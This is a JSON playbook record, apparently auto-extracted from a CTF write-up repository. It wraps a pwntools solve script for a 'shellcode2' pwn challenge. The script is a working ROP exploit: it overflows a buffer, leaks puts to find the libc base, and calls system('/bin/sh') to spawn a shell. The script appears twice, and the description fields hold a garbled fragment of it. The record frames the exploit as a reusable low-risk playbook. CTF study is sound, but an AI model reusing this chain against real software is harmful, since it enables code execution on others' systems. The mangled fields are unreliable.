@@ -1,0 +1,159 @@
+{
+  "id": "pwrwhitehats-bts-2026-writeups-5fc85b9609b0",
+  "technique_id": "TECH-5428BFBA6EDF4881",
+  "name": "challenge",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "!/usr/bin/env python3 exe = ELF(\"./a.out\") #gdb.attach(io)",
+  "concept": "!/usr/bin/env python3 exe = ELF(\"./a.out\") #gdb.attach(io)",
+  "objective": "Use the documented challenge script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "challenge",
+    "binary_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "PWrWhiteHats/BtS-2026-Writeups",
+    "url": "https://github.com/PWrWhiteHats/BtS-2026-Writeups/blob/64019cc2850bad31610780ce87689b74d3dc3977/pwn/shellcode2/challenge/solve.py",
+    "author": "PWrWhiteHats",
+    "license": "not stated",
+    "path": "pwn/shellcode2/challenge/solve.py",
+    "commit": "64019cc2850bad31610780ce87689b74d3dc3977",
+    "retrieved_at": "2026-11-27T12:55:22.875175+00:00",
+    "content_sha256": "23fb89c855063393114476469adfd1855d4f8807ce388c016064a79faf6f097d",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "04e7910e8f2e8d4ea8cf705cf1977a5d6b4bdec8a2a5714613edb3a50e7963bc",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/PWrWhiteHats/BtS-2026-Writeups/blob/64019cc2850bad31610780ce87689b74d3dc3977/pwn/shellcode2/challenge/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/PWrWhiteHats/BtS-2026-Writeups/blob/64019cc2850bad31610780ce87689b74d3dc3977/pwn/shellcode2/challenge/solve.py"
+  ],
+  "source_repository": "PWrWhiteHats/BtS-2026-Writeups",
+  "author": "PWrWhiteHats",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T12:55:22.875227+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "challenge",
+      "binary_exploitation",
+      "Python"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 exe = ELF(\"./a.out\") #gdb.attach(io)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "challenge",
+      "phase": "exploitation",
+      "title": "challenge",
+      "action": "Run the documented challenge script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n\nfrom pwn import *\n\nexe = ELF(\"./a.out_patched\")\n# exe = ELF(\"./a.out\")\nlibc = ELF(\"./libc.so.6\")\nld = ELF(\"./ld-linux-x86-64.so.2\")\n\ncontext.binary = exe\ncontext.terminal = \"alacritty -e\".split()\n\ndef conn():\n    if args.REMOTE:\n        io = remote(\"0\", 1337)\n    else:\n        if args.GDB:\n            io = gdb.debug([exe.path], aslr=False, api=False, gdbscript=\"\"\"\n            set follow-fork-mode parent\n            \"\"\")\n        else:\n            io = process([exe.path])\n            #gdb.attach(io)\n    return io\n\ndef main():\n    io = conn()\n    pop_rdi = ROP(exe).find_gadget(['pop rdi', 'ret'])[0]\n    ret = ROP(exe).find_gadget(['ret'])[0]\n    payload = b\"0<<\\x59\" + b\"3\" * 10\n    payload = payload + cyclic(138)\n    payload += p64(pop_rdi) + p64(0x404000)\n    payload += p64(0x401030) # plt puts\n    payload += p64(0x0000000000401460) # main\n    payload += b\"\\x02\"\n    io.send(payload)\n    io.recvuntil(b\"gave me: \")\n    io.recvline()\n    puts_leak = u64(io.recv(6).ljust(8, b\"\\x00\"))\n    info(f'{puts_leak = :#x}')\n\n    payload = b\"0<<\\x59\" + b\"3\" * 10\n    payload = payload + cyclic(138)\n    payload += p64(0x61616161) * 100\n    io.send(payload)\n\n    io.recvuntil(b\"gave me: \")\n\n    payload = b\"0<<\\x59\" + b\"3\" * 10\n    payload = payload + cyclic(138)\n    libc.address = puts_leak-0x8eb40\n    binsh = next(libc.search(b\"/bin/sh\"))\n    payload += p64(pop_rdi) + p64(binsh) + p64(libc.sym['system'])\n    io.send(payload)\n\n    io.interactive()\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 exe = ELF(\"./a.out\") #gdb.attach(io)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "challenge",
+      "phase": "exploitation",
+      "title": "challenge",
+      "action": "Run the documented challenge script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\n\nfrom pwn import *\n\nexe = ELF(\"./a.out_patched\")\n# exe = ELF(\"./a.out\")\nlibc = ELF(\"./libc.so.6\")\nld = ELF(\"./ld-linux-x86-64.so.2\")\n\ncontext.binary = exe\ncontext.terminal = \"alacritty -e\".split()\n\ndef conn():\n    if args.REMOTE:\n        io = remote(\"0\", 1337)\n    else:\n        if args.GDB:\n            io = gdb.debug([exe.path], aslr=False, api=False, gdbscript=\"\"\"\n            set follow-fork-mode parent\n            \"\"\")\n        else:\n            io = process([exe.path])\n            #gdb.attach(io)\n    return io\n\ndef main():\n    io = conn()\n    pop_rdi = ROP(exe).find_gadget(['pop rdi', 'ret'])[0]\n    ret = ROP(exe).find_gadget(['ret'])[0]\n    payload = b\"0<<\\x59\" + b\"3\" * 10\n    payload = payload + cyclic(138)\n    payload += p64(pop_rdi) + p64(0x404000)\n    payload += p64(0x401030) # plt puts\n    payload += p64(0x0000000000401460) # main\n    payload += b\"\\x02\"\n    io.send(payload)\n    io.recvuntil(b\"gave me: \")\n    io.recvline()\n    puts_leak = u64(io.recv(6).ljust(8, b\"\\x00\"))\n    info(f'{puts_leak = :#x}')\n\n    payload = b\"0<<\\x59\" + b\"3\" * 10\n    payload = payload + cyclic(138)\n    payload += p64(0x61616161) * 100\n    io.send(payload)\n\n    io.recvuntil(b\"gave me: \")\n\n    payload = b\"0<<\\x59\" + b\"3\" * 10\n    payload = payload + cyclic(138)\n    libc.address = puts_leak-0x8eb40\n    binsh = next(libc.search(b\"/bin/sh\"))\n    payload += p64(pop_rdi) + p64(binsh) + p64(libc.sym['system'])\n    io.send(payload)\n\n    io.interactive()\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T12:55:24.219159+00:00",
+  "updated_at": "2026-11-27T12:55:24.219179+00:00"
+}
